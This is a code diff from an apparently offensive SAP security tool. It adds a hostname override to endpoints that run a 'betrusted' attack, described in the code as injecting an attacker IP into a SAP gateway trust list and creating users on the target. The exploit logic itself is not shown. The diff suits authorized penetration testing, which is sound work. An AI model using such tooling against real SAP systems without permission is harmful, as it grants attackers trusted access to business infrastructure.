@@ -12922,6 +12922,10 @@ def create_app(api: SAPMAPApi) -> Bottle:
         # kwarg betrusted() auto-swaps to sock.getsockname() and the
         # operator's manually-chosen IP never reaches the GW's trust list.
         force_attacker_ip = bool(data.get("force_attacker_ip", False))
+        # PR #407: per-call override for the AS-registration hostname.
+        # Empty → use the node-persisted value (set via Set 10KBLAZE
+        # Our Hostname ctx-menu) → otherwise socket.gethostname().
+        our_hostname = (data.get("our_hostname", "") or "").strip()
 
         stop_event = threading.Event()
         key = f"{sid}:betrusted_chain"
@@ -12936,6 +12940,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
                     client=client,
                     stop_event=stop_event,
                     force_attacker_ip=force_attacker_ip,
+                    our_hostname=our_hostname,
                 )
                 if created:
                     api.state.track_created_user(created)
@@ -12964,6 +12969,10 @@ def create_app(api: SAPMAPApi) -> Bottle:
         # also set it per-node via Set 10KBLAZE Attacker IP; try_betrusted
         # _chain reads node.attacker_ip_override as a secondary fallback.
         force_attacker_ip = bool(data.get("force_attacker_ip", False))
+        # PR #407: per-call override for the AS-registration hostname.
+        # Empty → use the node-persisted value (set via Set 10KBLAZE
+        # Our Hostname ctx-menu) → otherwise socket.gethostname().
+        our_hostname = (data.get("our_hostname", "") or "").strip()
 
         if not node.ms_port:
             return json.dumps({"error": "MS internal port not known — run Check MS first"})
@@ -12978,10 +12987,11 @@ def create_app(api: SAPMAPApi) -> Bottle:
             try:
                 _ip_desc = attacker_ip or "<auto-detect>"
                 _force_desc = " (force=True)" if force_attacker_ip else ""
+                _host_desc = f" as {our_hostname}" if our_hostname else ""
                 print(f"[*] {sid}: Running betrusted attack on "
                       f"{node.ip or node.hostname}:{node.ms_port} "
                       f"→ injecting {_ip_desc} into gateway trust list"
-                      f"{_force_desc}")
+                      f"{_force_desc}{_host_desc}")
                 # try_betrusted_chain keeps the MS connection alive while polling GW
                 ok = sapmap_exploit.try_betrusted_chain(
                     node, api.state,
@@ -12989,6 +12999,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
                     nilist_wait=nilist_wait,
                     stop_event=stop_event,
                     force_attacker_ip=force_attacker_ip,
+                    our_hostname=our_hostname,
                 )
                 if stop_event.is_set():
                     pass   # exploit already logged cancellation
